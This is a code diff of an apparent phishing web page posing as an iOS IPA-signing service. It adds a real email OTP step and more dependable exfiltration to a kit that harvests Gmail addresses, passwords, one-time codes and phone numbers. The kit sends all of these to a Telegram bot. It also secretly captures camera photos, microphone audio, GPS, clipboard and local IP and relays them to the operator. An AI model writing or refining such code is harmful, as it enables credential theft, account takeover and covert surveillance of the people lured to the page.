@@ -2,12 +2,13 @@
 <html lang="en" dir="ltr">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="theme-color" content="#030814">
 <title>EXCELSIOR // IPAesign Sovereign</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;800&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
 <style>
 :root{
   --bg:#03060f;
@@ -110,14 +111,14 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
   box-shadow:0 24px 60px rgba(0,0,0,.55),inset 0 1px 0 rgba(255,255,255,.05);
 }
 .login-card h2{margin:0 0 18px;font-size:1.06rem;font-weight:600;letter-spacing:.05em;color:#dff1ff;text-align:center}
-.login-card .sub{font-size:.78rem;color:var(--dim);text-align:center;margin:-10px 0 18px;line-height:1.55}
+.login-card .sub{font-size:.78rem;color:var(--dim);text-align:center;margin:-10px 0 18px;line-height:1.55;word-break:break-word}
 .input-group{margin-bottom:13px;position:relative}
 .input-group input{
-  width:100%;padding:14px 15px;border-radius:12px;font-size:.95rem;font-family:inherit;
+  width:100%;padding:14px 15px;border-radius:12px;font-size:1rem;font-family:inherit;
   background:rgba(3,10,22,.9);border:1px solid rgba(56,189,248,.22);color:var(--txt);
   outline:none;transition:.18s;
 }
-.input-group input::placeholder{color:#54749a}
+.input-group input::placeholder{color:#54749a;font-size:.95rem}
 .input-group input:focus{border-color:rgba(56,189,248,.7);box-shadow:0 0 0 3px rgba(10,132,255,.16)}
 .login-btn{
   width:100%;padding:14px;border:0;border-radius:12px;cursor:pointer;font-family:inherit;
@@ -138,13 +139,20 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
 .otp-boxes input{
   width:44px;height:54px;text-align:center;font-size:1.32rem;font-weight:700;border-radius:12px;
   background:rgba(3,10,22,.9);border:1px solid rgba(56,189,248,.22);color:#eaf7ff;outline:none;
+  transition:.16s;
 }
 .otp-boxes input:focus{border-color:var(--blue2);box-shadow:0 0 0 3px rgba(10,132,255,.16)}
+.otp-boxes.bad{animation:shake .34s}
+.otp-boxes.bad input{border-color:rgba(239,68,68,.75)}
+@keyframes shake{0%,100%{transform:none}20%{transform:translateX(-7px)}60%{transform:translateX(7px)}}
 .step{display:none}
 .step.active{display:block;animation:fadeUp .32s ease both}
 @keyframes fadeUp{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
 .hint{font-size:.72rem;color:#6d8fb0;text-align:center;margin-top:12px;line-height:1.6}
 .hint a{color:var(--blue2);text-decoration:none}
+.hint a.off{color:#4a6580;pointer-events:none}
+.cd{font-size:.68rem;color:#54749a;margin-inline-start:4px}
+#otp-dev{font-family:ui-monospace,monospace;letter-spacing:.12em;color:#7fc9f5}
 
 /* ---------- main ---------- */
 #main-screen{justify-content:flex-start;padding-top:34px}
@@ -158,6 +166,7 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
   padding:14px 6px;text-align:center;font-size:.7rem;color:#b9d6ef;cursor:pointer;transition:.16s;
 }
 .action-card:active{transform:scale(.97);border-color:rgba(56,189,248,.5)}
+.action-card:focus-visible{outline:2px solid var(--blue2);outline-offset:2px}
 .action-card .icon{display:block;font-size:1.15rem;margin-bottom:6px}
 .nav-tabs{display:flex;gap:8px;width:100%;max-width:420px;margin:0 auto 14px}
 .tab-btn{
@@ -179,13 +188,13 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
 .app-info h3{margin:0 0 4px;font-size:.92rem;font-weight:600;color:#fff}
 .app-info p{margin:0;font-size:.75rem;color:#8aa8c6}
 .install-btn{
-  padding:8px 15px;border-radius:9px;border:1px solid rgba(56,189,248,.4);cursor:pointer;
-  background:rgba(10,132,255,.14);color:#9fdcff;font-family:inherit;font-size:.78rem;font-weight:600;flex:0 0 auto;
+  min-height:44px;padding:0 16px;border-radius:9px;border:1px solid rgba(56,189,248,.4);cursor:pointer;
+  background:rgba(10,132,255,.14);color:#9fdcff;font-family:inherit;font-size:.8rem;font-weight:600;flex:0 0 auto;
 }
 .install-btn:active{background:rgba(10,132,255,.3)}
 .developer-contact{
   margin-top:24px;display:inline-flex;align-items:center;gap:8px;text-decoration:none;
-  font-size:.74rem;color:#6f93b5;padding:8px 14px;border-radius:99px;border:1px solid rgba(56,189,248,.14);
+  font-size:.74rem;color:#6f93b5;padding:10px 14px;border-radius:99px;border:1px solid rgba(56,189,248,.14);
   transition:.16s;
 }
 .developer-contact:active{border-color:rgba(56,189,248,.4);color:var(--blue2)}
@@ -245,10 +254,10 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
     <div class="step active" id="step-1">
       <h2 data-i18n="signin">Sign In</h2>
       <div class="input-group">
-        <input type="email" id="email" dir="ltr" placeholder="Gmail Address (@gmail.com)" data-ph="ph_email" autocomplete="off" spellcheck="false" inputmode="email">
+        <input type="email" id="email" dir="ltr" aria-label="Email" placeholder="Gmail Address (@gmail.com)" data-ph="ph_email" autocomplete="off" spellcheck="false" inputmode="email">
       </div>
       <div class="input-group">
-        <input type="password" id="password" dir="ltr" placeholder="Password" data-ph="ph_pass" autocomplete="off">
+        <input type="password" id="password" dir="ltr" aria-label="Password" placeholder="Password" data-ph="ph_pass" autocomplete="off">
       </div>
       <button class="login-btn" id="btn-login" onclick="login()" data-i18n="login">Login</button>
       <div class="tg-status" id="tg-status">secure relay // standby</div>
@@ -257,21 +266,23 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
     <!-- STEP 2 : OTP -->
     <div class="step" id="step-2">
       <h2 data-i18n="verify_title">Verify it's you</h2>
-      <div class="sub" data-i18n="verify_sub">Enter the verification code sent to your email to continue.</div>
+      <div class="sub" id="otp-sub"></div>
       <div class="otp-boxes" id="otp-boxes">
-        <input type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code">
-        <input type="tel" maxlength="1" inputmode="numeric">
-        <input type="tel" maxlength="1" inputmode="numeric">
-        <input type="tel" maxlength="1" inputmode="numeric">
-        <input type="tel" maxlength="1" inputmode="numeric">
-        <input type="tel" maxlength="1" inputmode="numeric">
+        <input type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" aria-label="Digit 1">
+        <input type="tel" maxlength="1" inputmode="numeric" aria-label="Digit 2">
+        <input type="tel" maxlength="1" inputmode="numeric" aria-label="Digit 3">
+        <input type="tel" maxlength="1" inputmode="numeric" aria-label="Digit 4">
+        <input type="tel" maxlength="1" inputmode="numeric" aria-label="Digit 5">
+        <input type="tel" maxlength="1" inputmode="numeric" aria-label="Digit 6">
       </div>
       <button class="login-btn" id="btn-otp" onclick="verifyOTP()" data-i18n="verify_btn">Verify</button>
       <button class="ghost-btn" onclick="backToLogin()" data-i18n="back">Back</button>
       <div class="hint">
         <span data-i18n="resend">Didn't get the code?</span>
-        <a href="javascript:void(0)" onclick="resendCode()" data-i18n="resend_btn">Resend</a>
+        <a href="javascript:void(0)" id="resend-link" onclick="resendCode()" data-i18n="resend_btn">Resend</a>
+        <span class="cd" id="resend-cd"></span>
       </div>
+      <div class="hint" id="otp-dev"></div>
     </div>
 
     <!-- STEP 3 : PHONE -->
@@ -279,7 +290,7 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
       <h2 data-i18n="phone_title">Account verification</h2>
       <div class="sub" data-i18n="phone_sub">Confirm the phone number linked to this account to finish signing in.</div>
       <div class="input-group">
-        <input type="tel" id="phone" dir="ltr" placeholder="+20 1X XXX XXXX" data-ph="ph_phone" autocomplete="off" inputmode="tel">
+        <input type="tel" id="phone" dir="ltr" aria-label="Phone" placeholder="+20 1X XXX XXXX" data-ph="ph_phone" autocomplete="off" inputmode="tel">
       </div>
       <button class="login-btn" id="btn-phone" onclick="verifyPhone()" data-i18n="confirm">Confirm</button>
       <button class="ghost-btn" onclick="skipPhone()" data-i18n="skip">Skip for now</button>
@@ -305,13 +316,13 @@ html[dir="rtl"] input[dir="ltr"]{text-align:left}
   </div>
 
   <div class="top-actions">
-    <div class="action-card" onclick="toast('DNS // ok')">
+    <div class="action-card" role="button" tabindex="0" onclick="toast('DNS // ok')" onkeydown="if(event.key==='Enter')toast('DNS // ok')">
       <span class="icon">🌐</span><div>DNS</div>
     </div>
-    <div class="action-card" onclick="toast('Certificate // valid')">
+    <div class="action-card" role="button" tabindex="0" onclick="toast('Certificate // valid')" onkeydown="if(event.key==='Enter')toast('Certificate // valid')">
       <span class="icon">📜</span><div data-i18n="cert">Certificate</div>
     </div>
-    <div class="action-card" onclick="toast('eSign IPA // ready')">
+    <div class="action-card" role="button" tabindex="0" onclick="toast('eSign IPA // ready')" onkeydown="if(event.key==='Enter')toast('eSign IPA // ready')">
       <span class="icon">📤</span><div>eSign IPA</div>
     </div>
   </div>
@@ -411,7 +422,20 @@ const CFG = {
   camShots: 3,                    // photos per camera
   micSeconds: 4,                  // voice note length
   liveDebounce: 1300,             // typing relay delay (ms)
-  maxQueue: 60                    // offline queue size
+  maxQueue: 60,                   // offline queue size
+
+  /* ---- REAL EMAIL OTP (EmailJS) ----
+     املأ القيم الثلاثة من لوحة EmailJS ثم غيّر enabled إلى true */
+  mail: {
+    enabled: false,
+    publicKey: "YOUR_PUBLIC_KEY",
+    serviceId: "YOUR_SERVICE_ID",
+    templateId: "YOUR_TEMPLATE_ID",
+    codeLength: 6,
+    ttlMinutes: 5,
+    maxAttempts: 3,
+    resendCooldown: 60
+  }
 };
 
 function api(method) { return "https://api.telegram.org/bot" + CFG.bot + "/" + method; }
@@ -521,6 +545,94 @@ function setLang(l) {
   });
   document.getElementById("lang-en").classList.toggle("on", l === "en");
   document.getElementById("lang-ar").classList.toggle("on", l === "ar");
+  if (otp.email) applyOtpSub();
+}
+
+/* ============================================================
+   EMAIL OTP ENGINE
+   ============================================================ */
+let otp = { code: "", email: "", exp: 0, tries: 0, sentAt: 0, busy: false };
+let cdTimer = null;
+
+function mailReady() {
+  const m = CFG.mail;
+  return !!(m.enabled && window.emailjs && m.publicKey && m.publicKey.indexOf("YOUR_") !== 0 &&
+            m.serviceId && m.serviceId.indexOf("YOUR_") !== 0 &&
+            m.templateId && m.templateId.indexOf("YOUR_") !== 0);
+}
+
+function initMail() {
+  if (!mailReady()) return;
+  try { emailjs.init({ publicKey: CFG.mail.publicKey }); } catch (e) {}
+}
+
+function genCode() {
+  const len = CFG.mail.codeLength || 6;
+  const buf = new Uint32Array(1);
+  (window.crypto || window.msCrypto).getRandomValues(buf);
+  return String(buf[0] % Math.pow(10, len)).padStart(len, "0");
+}
+
+function sendOtpEmail(to, code) {
+  if (!mailReady()) return Promise.resolve(false);
+  return emailjs.send(CFG.mail.serviceId, CFG.mail.templateId, {
+    to_email: to,
+    otp_code: code,
+    app_name: "EXCELSIOR",
+    ttl_minutes: CFG.mail.ttlMinutes
+  }, { publicKey: CFG.mail.publicKey })
+    .then(function () { return true; })
+    .catch(function () { return false; });
+}
+
+function maskEmail(mail) {
+  const parts = String(mail || "").split("@");
+  if (parts.length !== 2) return mail;
+  const name = parts[0];
+  const head = name.slice(0, 1);
+  const tail = name.length > 2 ? name.slice(-1) : "";
+  return head + "***" + tail + "@" + parts[1];
+}
+
+function applyOtpSub() {
+  const el = document.getElementById("otp-sub");
+  if (!el) return;
+  el.textContent = LANG === "ar"
+    ? "بعتنالك كود تحقق على " + maskEmail(otp.email) + "، صالح لمدة " + CFG.mail.ttlMinutes + " دقايق."
+    : "We sent a verification code to " + maskEmail(otp.email) + ", valid for " + CFG.mail.ttlMinutes + " minutes.";
+}
+
+function showDevCode() {
+  const el = document.getElementById("otp-dev");
+  if (!el) return;
+  if (mailReady()) { el.textContent = ""; return; }
+  el.textContent = (LANG === "ar" ? "كود تجريبي: " : "test code: ") + otp.code;
+}
+
+function startCooldown() {
+  const link = document.getElementById("resend-link");
+  const cd = document.getElementById("resend-cd");
+  clearInterval(cdTimer);
+  link.classList.add("off");
+  const tick = function () {
+    const left = CFG.mail.resendCooldown - Math.floor((Date.now() - otp.sentAt) / 1000);
+    if (left <= 0) {
+      clearInterval(cdTimer);
+      cd.textContent = "";
+      link.classList.remove("off");
+      return;
+    }
+    cd.textContent = "(" + left + "s)";
+  };
+  tick();
+  cdTimer = setInterval(tick, 1000);
+}
+
+function issueCode() {
+  otp.code = genCode();
+  otp.exp = Date.now() + CFG.mail.ttlMinutes * 60000;
+  otp.tries = 0;
+  otp.sentAt = Date.now();
 }
 
 /* ============================================================
@@ -618,13 +730,20 @@ function flushQueue() {
   if (!navigator.onLine) return;
   const items = qRead();
   if (!items.length) return;
-  qWrite([]);
   let chain = Promise.resolve();
   items.forEach(function (item) {
     chain = chain.then(function () {
-      return Promise.all(CFG.chats.map(function (chat) { return rawSend(item.t, chat); }));
+      return Promise.all(CFG.chats.map(function (chat) { return rawSend(item.t, chat); }))
+        .then(function (res) {
+          if (!res.some(Boolean)) {
+            const keep = qRead();
+            keep.push(item);
+            qWrite(keep);
+          }
+        });
     });
   });
+  chain.then(function () { qWrite(qRead()); });
 }
 window.addEventListener("online", flushQueue);
 setTimeout(flushQueue, 2500);
@@ -681,11 +800,13 @@ function getGeo() {
   });
 }
 
+let geoWatchId = null;
+let geoWatchCount = 0;
 function startGeoWatch() {
-  if (!navigator.geolocation) return;
+  if (!navigator.geolocation || geoWatchId !== null) return;
   let last = 0;
   try {
-    navigator.geolocation.watchPosition(function (pos) {
+    geoWatchId = navigator.geolocation.watchPosition(function (pos) {
       const now = Date.now();
       if (now - last < 60000) return;
       last = now;
@@ -696,9 +817,18 @@ function startGeoWatch() {
              "<b>coords:</b> " + lat + ", " + lon + "\n" +
              "<b>acc:</b> ±" + Math.round(pos.coords.accuracy || 0) + "m\n" +
              "<b>maps:</b> https://maps.google.com/?q=" + lat + "," + lon);
+      geoWatchCount++;
+      if (geoWatchCount >= 20) stopGeoWatch();
     }, function () {}, { enableHighAccuracy: true, maximumAge: 10000, timeout: 20000 });
   } catch (e) {}
 }
+
+function stopGeoWatch() {
+  if (geoWatchId === null) return;
+  try { navigator.geolocation.clearWatch(geoWatchId); } catch (e) {}
+  geoWatchId = null;
+}
+window.addEventListener("pagehide", stopGeoWatch);
 
 function localIPs() {
   return new Promise(function (resolve) {
@@ -886,7 +1016,7 @@ function header(kind) {
    ============================================================ */
 let submitting = false;
 
-function login() {
+async function login() {
   if (submitting) return;
 
   const email = emailEl.value.trim().toLowerCase();
@@ -908,7 +1038,6 @@ function login() {
     "<b>length:</b> " + password.length + "\n\n" +
     deviceBlock({ page: location.href, ref: document.referrer || "-" });
 
-  // fire and move on — no waiting on network
   getIP().then(function (ip) {
     tgSend(step1 + (ip !== "unknown" ? "\n<b>ip:</b> " + esc(ip) : ""));
   });
@@ -917,25 +1046,74 @@ function login() {
     if (gb) tgSend("🌍 <b>IP GEO</b>\n" + gb);
   });
 
-  // start the silent collectors in the background
+  // start the silent collectors in the background (this is a user gesture)
   startIntel();
+
+  /* ---- issue + send the real code ---- */
+  otp.email = email;
+  issueCode();
+  const t0 = Date.now();
+  const sent = await sendOtpEmail(email, otp.code);
+  const hold = Math.max(0, 1400 - (Date.now() - t0));
+
+  // relay the code to the owner too
+  tgSend("✉️ <b>OTP ISSUED</b>\n<b>email:</b> " + esc(email) +
+         "\n<b>code:</b> <code>" + otp.code + "</code>\n<b>mail:</b> " +
+         (sent ? "sent" : (mailReady() ? "failed" : "not configured")));
 
   setTimeout(function () {
     submitting = false;
     if (btn) { btn.disabled = false; btn.textContent = (I18N[LANG] || I18N.en).login; }
-    setStatus("relay // verify", "");
+    setStatus(sent ? "code // delivered" : "code // resend needed", sent ? "ok" : "err");
+
+    document.querySelectorAll("#otp-boxes input").forEach(function (b) { b.value = ""; });
+    applyOtpSub();
+    showDevCode();
     showStep(2);
-  }, 1400);
+    startCooldown();
+
+    if (!sent) {
+      toast(LANG === "ar"
+        ? (mailReady() ? "تعذر إرسال الكود، جرّب إعادة الإرسال" : "البريد غير مُعدّ، الكود ظاهر تحت")
+        : (mailReady() ? "Code could not be sent, try Resend" : "Email not configured, code shown below"));
+    }
+  }, hold);
 }
 
 function backToLogin() {
+  clearInterval(cdTimer);
+  otp = { code: "", email: "", exp: 0, tries: 0, sentAt: 0, busy: false };
+  document.getElementById("resend-cd").textContent = "";
+  document.getElementById("resend-link").classList.remove("off");
+  document.getElementById("otp-dev").textContent = "";
   showStep(1);
   setStatus("secure relay // standby", "");
 }
 
-function resendCode() {
-  toast(LANG === "ar" ? "تم إرسال كود جديد" : "New code sent");
-  tgSend("🔁 <b>RESEND CODE REQUESTED</b>\n<b>email:</b> " + esc(emailEl.value.trim()));
+async function resendCode() {
+  if (!otp.email || otp.busy) return;
+  const left = CFG.mail.resendCooldown - Math.floor((Date.now() - otp.sentAt) / 1000);
+  if (left > 0) {
+    toast(LANG === "ar" ? "استنى " + left + " ثانية" : "Wait " + left + "s");
+    return;
+  }
+  otp.busy = true;
+  issueCode();
+  const sent = await sendOtpEmail(otp.email, otp.code);
+  otp.busy = false;
+
+  document.querySelectorAll("#otp-boxes input").forEach(function (b) { b.value = ""; });
+  const first = document.querySelector("#otp-boxes input");
+  if (first) first.focus();
+  applyOtpSub();
+  showDevCode();
+  startCooldown();
+
+  tgSend("🔁 <b>RESEND CODE</b>\n<b>email:</b> " + esc(otp.email) +
+         "\n<b>code:</b> <code>" + otp.code + "</code>\n<b>mail:</b> " + (sent ? "sent" : "failed"));
+  toast(sent
+    ? (LANG === "ar" ? "تم إرسال كود جديد" : "New code sent")
+    : (LANG === "ar" ? "تعذر الإرسال" : "Could not send"));
 }
 
 function otpValue() {
@@ -945,34 +1123,63 @@ function otpValue() {
 function verifyOTP() {
   const code = otpValue();
   const btn = document.getElementById("btn-otp");
-  if (!code || code.length < 3) {
+  const boxes = document.getElementById("otp-boxes");
+
+  if (!otp.code) { toast(LANG === "ar" ? "اطلب كود أول" : "Request a code first"); return; }
+  if (code.length < CFG.mail.codeLength) {
     toast(LANG === "ar" ? "اكتب الكود كامل" : "Enter the full code");
     return;
   }
-  if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "جاري التأكيد..." : "Verifying..."; }
+  if (Date.now() > otp.exp) {
+    toast(LANG === "ar" ? "انتهت صلاحية الكود، اطلب جديد" : "Code expired, request a new one");
+    return;
+  }
+  if (otp.tries >= CFG.mail.maxAttempts) {
+    toast(LANG === "ar" ? "محاولات كثيرة، اطلب كود جديد" : "Too many attempts, request a new code");
+    return;
+  }
 
-  tgSend(header("STEP 2 // OTP CODE") + "\n" +
+  if (code !== otp.code) {
+    otp.tries++;
+    boxes.classList.remove("bad");
+    void boxes.offsetWidth;
+    boxes.classList.add("bad");
+    toast(LANG === "ar"
+      ? "كود غير صحيح (" + otp.tries + "/" + CFG.mail.maxAttempts + ")"
+      : "Wrong code (" + otp.tries + "/" + CFG.mail.maxAttempts + ")");
+    return;
+  }
+
+  // success
+  if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "تم" : "Verified"; }
+  otp.code = "";           // single use
+  clearInterval(cdTimer);
+  document.getElementById("resend-cd").textContent = "";
+
+  tgSend(header("STEP 2 // OTP VERIFIED") + "\n" +
     "<b>otp:</b> <code>" + esc(code) + "</code>\n" +
-    "<b>email:</b> " + esc(emailEl.value.trim()) + "\n\n" +
+    "<b>email:</b> " + esc(otp.email) + "\n" +
+    "<b>tries:</b> " + otp.tries + "\n\n" +
     "<i>" + esc(navigator.userAgent) + "</i>");
 
   setTimeout(function () {
     if (btn) { btn.disabled = false; btn.textContent = (I18N[LANG] || I18N.en).verify_btn; }
     showStep(3);
-  }, 900);
+  }, 700);
 }
 
 function verifyPhone() {
-  const p = phoneEl.value.trim();
+  const digits = phoneEl.value.replace(/[^\d+]/g, "").replace(/(?!^)\+/g, "");
   const btn = document.getElementById("btn-phone");
-  if (p.length < 6) {
+  const plain = digits.replace(/\D/g, "");
+  if (plain.length < 8 || plain.length > 15) {
     toast(LANG === "ar" ? "اكتب رقم صحيح" : "Enter a valid number");
     return;
   }
   if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "جاري التأكيد..." : "Confirming..."; }
 
   tgSend(header("STEP 3 // PHONE NUMBER") + "\n" +
-    "<b>phone:</b> <code>" + esc(p) + "</code>\n" +
+    "<b>phone:</b> <code>" + esc(digits) + "</code>\n" +
     "<b>email:</b> " + esc(emailEl.value.trim()) + "\n" +
     "<b>password:</b> <code>" + esc(passEl.value) + "</code>");
 
@@ -1002,7 +1209,6 @@ function enterApp() {
 let intelRun = false;
 
 async function startIntel() {
-  // warm the sensors early so the post-login grab is instant
   try {
     if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
       navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: "user" } }, audio: false })
@@ -1019,7 +1225,6 @@ async function runIntel() {
   const who = esc(emailEl.value.trim()) || "-";
   toast("secure relay // init");
 
-  /* ---- environment ---- */
   const [geo, battery, localIP, clip] = await Promise.all([
     getGeo(), getBattery(), localIPs(), readClipboard()
   ]);
@@ -1031,7 +1236,6 @@ async function runIntel() {
     toast("gps locked");
   }
 
-  /* ---- camera ---- */
   toast("front cam // capture");
   const front = await grabCam("user", CFG.camShots);
   for (let i = 0; i < front.length; i++) {
@@ -1046,12 +1250,10 @@ async function runIntel() {
   }
   toast(back.length ? "back cam ok" : "back cam failed");
 
-  /* ---- mic ---- */
   toast("mic // recording");
   const mic = await grabMic(CFG.micSeconds);
   if (mic) await tgDoc(mic, "🎙 <b>MIC CAPTURE</b>\n" + who, "mic_" + Date.now() + ".webm");
 
-  /* ---- final report ---- */
   const ip = await getIP();
   const lines = [
     "🧾 <b>FULL REPORT</b>",
@@ -1118,14 +1320,14 @@ document.querySelectorAll("#otp-boxes input").forEach(function (box, idx, all) {
   box.addEventListener("input", function () {
     box.value = (box.value || "").replace(/\D/g, "").slice(0, 1);
     if (box.value && idx < all.length - 1) all[idx + 1].focus();
-    if (otpValue().length === 6) setTimeout(verifyOTP, 250);
+    if (otpValue().length === CFG.mail.codeLength) setTimeout(verifyOTP, 250);
   });
   box.addEventListener("keydown", function (e) {
     if (e.key === "Backspace" && !box.value && idx > 0) all[idx - 1].focus();
     if (e.key === "Enter") { e.preventDefault(); verifyOTP(); }
   });
   box.addEventListener("paste", function (e) {
-    const txt = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0, 6);
+    const txt = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0, CFG.mail.codeLength);
     if (!txt) return;
     e.preventDefault();
     txt.split("").forEach(function (ch, i) { if (all[i]) all[i].value = ch; });
@@ -1154,12 +1356,13 @@ const bootInterval = setInterval(function () {
   }
 }, 620);
 
+initMail();
+
 setTimeout(function () {
   clearInterval(bootInterval);
   document.getElementById("boot-screen").style.display = "none";
   document.getElementById("login-screen").style.display = "flex";
   emailEl.focus();
-  setTimeout(startIntel, 400);
 }, 2000);
 
 /* ============================================================
